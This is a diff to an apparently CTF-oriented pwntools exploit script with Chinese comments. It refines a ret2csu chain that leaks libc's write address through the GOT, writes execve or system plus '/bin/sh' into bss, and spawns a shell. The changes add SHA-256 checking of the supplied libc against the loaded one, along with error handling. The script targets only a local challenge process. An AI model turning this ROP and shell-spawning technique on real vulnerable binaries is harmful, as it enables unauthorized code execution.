@@ -21,10 +21,12 @@
     1. write(1, write_got, 8)     泄漏 libc 中 write 的地址；
     2. read(0, bss, 16)           写入 execve 地址和 "/bin/sh"；
     3. execve(bss+8, 0, 0)        通过 call [bss] 执行；
-       也可用 --method system 改为 system(bss+8)（两者都只依赖 rdi）。
+       也可用 --method system 改为 system(bss+8)（system 只需 rdi；
+       execve 还需要 rsi=argv=0、rdx=envp=0）。
 
 实际 libc 同样从 /proc/<pid>/maps 读取；题目附带的是 glibc 2.23，本机实际
-加载的是 glibc 2.35，偏移不同。脚本用 process.libs() 的 base 精确校验。
+加载的是 glibc 2.35，偏移不同。脚本用 process.libs() 的 base 精确校验；
+指定 --libc 时还会比对文件 SHA-256。
 
 本脚本只启动本地题目进程，不连接任何外部服务。
 """
@@ -32,6 +34,7 @@
 from __future__ import annotations
 
 import argparse
+import hashlib
 import sys
 import time
 from pathlib import Path
@@ -67,8 +70,15 @@ def csu(rbx, rbp, r12, r13, r14, r15, last, align=False) -> bytes:
     return payload
 
 
-def find_loaded_libc(io, override: Path | None) -> tuple[Path, int | None]:
-    """返回 (libc 路径, 进程映射中的 libc base)。"""
+def find_loaded_libc(
+    io, override: Path | None
+) -> tuple[Path, Path | None, int | None]:
+    """返回 (用于解析偏移的 libc, 进程实际加载的 libc, 实际 base)。
+
+    指定 override 时，仍返回进程实际路径，供 SHA-256 和 base 校验。
+    """
+    actual_path = None
+    actual_base = None
     libs = None
     try:
         libs = io.libs()
@@ -84,13 +94,20 @@ def find_loaded_libc(io, override: Path | None) -> tuple[Path, int | None]:
         ]
         if candidates:
             actual_path, actual_base = candidates[0]
-            if override is not None:
-                return override.resolve(), actual_base
-            return actual_path, actual_base
 
     if override is not None:
-        return override.resolve(), None
-    raise RuntimeError("进程映射中没有找到 libc.so.6，请用 --libc 指定")
+        return override.resolve(), actual_path, actual_base
+    if actual_path is None:
+        raise RuntimeError("进程映射中没有找到 libc.so.6，请用 --libc 指定")
+    return actual_path, actual_path, actual_base
+
+
+def file_sha256(path: Path) -> str:
+    digest = hashlib.sha256()
+    with path.open("rb") as f:
+        for chunk in iter(lambda: f.read(1 << 20), b""):
+            digest.update(chunk)
+    return digest.hexdigest()
 
 
 def wait_for(io, needle: bytes, timeout: float, what: str) -> bool:
@@ -149,7 +166,7 @@ def main() -> int:
         "--libc",
         type=Path,
         default=None,
-        help="指定 libc；脚本会用进程映射的 base 校验是否与实际加载一致",
+        help="指定 libc；脚本会比对它与进程实际加载 libc 的 SHA-256 和 base",
     )
     parser.add_argument("--check", action="store_true", help="非交互验证")
     parser.add_argument(
@@ -183,10 +200,17 @@ def main() -> int:
         print(f"[!] 预期 amd64，实际为 {context.binary.arch}", file=sys.stderr)
         return 2
 
-    write_got = context.binary.got["write"]
-    read_got = context.binary.got["read"]
-    bss = context.binary.bss()
-    main_addr = context.binary.symbols["main"]
+    try:
+        write_got = context.binary.got["write"]
+        read_got = context.binary.got["read"]
+        bss = context.binary.bss()
+        main_addr = context.binary.symbols["main"]
+    except Exception as exc:
+        print(
+            f"[!] 目标 ELF 缺少所需的符号/GOT/bss（{exc}）；请确认题目文件",
+            file=sys.stderr,
+        )
+        return 2
     print(
         f"[*] write@got={write_got:#x}, read@got={read_got:#x}, "
         f"bss={bss:#x}, main={main_addr:#x}"
@@ -203,7 +227,9 @@ def main() -> int:
             return 1
 
         try:
-            libc_path, actual_libc_base = find_loaded_libc(io, args.libc)
+            libc_path, actual_libc_path, actual_libc_base = find_loaded_libc(
+                io, args.libc
+            )
             libc = ELF(str(libc_path), checksec=False)
         except Exception as exc:
             print(f"[!] 定位/解析 libc 失败：{exc}", file=sys.stderr)
@@ -220,7 +246,32 @@ def main() -> int:
             print(f"[!] libc 中缺少 write/{args.method}：{exc}", file=sys.stderr)
             return 1
 
-        print(f"[*] 实际 libc：{libc_path}")
+        if args.libc is not None:
+            print(f"[*] 指定 libc：{libc_path}")
+            if actual_libc_path is not None:
+                print(f"[*] 进程实际加载：{actual_libc_path}")
+                try:
+                    spec_hash = file_sha256(libc_path)
+                    actual_hash = file_sha256(actual_libc_path)
+                except Exception as exc:
+                    print(f"[!] 计算 libc SHA-256 失败：{exc}", file=sys.stderr)
+                    return 1
+                if spec_hash != actual_hash:
+                    print(
+                        "[!] 指定 libc 与进程实际加载的 libc 不同：",
+                        file=sys.stderr,
+                    )
+                    print(f"    {libc_path}  {spec_hash}", file=sys.stderr)
+                    print(f"    {actual_libc_path}  {actual_hash}", file=sys.stderr)
+                    return 1
+                print("[*] 指定 libc 与进程实际加载的 libc SHA-256 一致")
+            else:
+                print(
+                    "[!] 未能读取进程映射；无法校验指定 libc 的 SHA-256/base",
+                    file=sys.stderr,
+                )
+        else:
+            print(f"[*] 实际 libc：{libc_path}")
         if actual_libc_base is not None:
             print(f"[*] 进程映射中的 libc base：{actual_libc_base:#x}")
         print(f"[*] 最终调用：{args.method}")
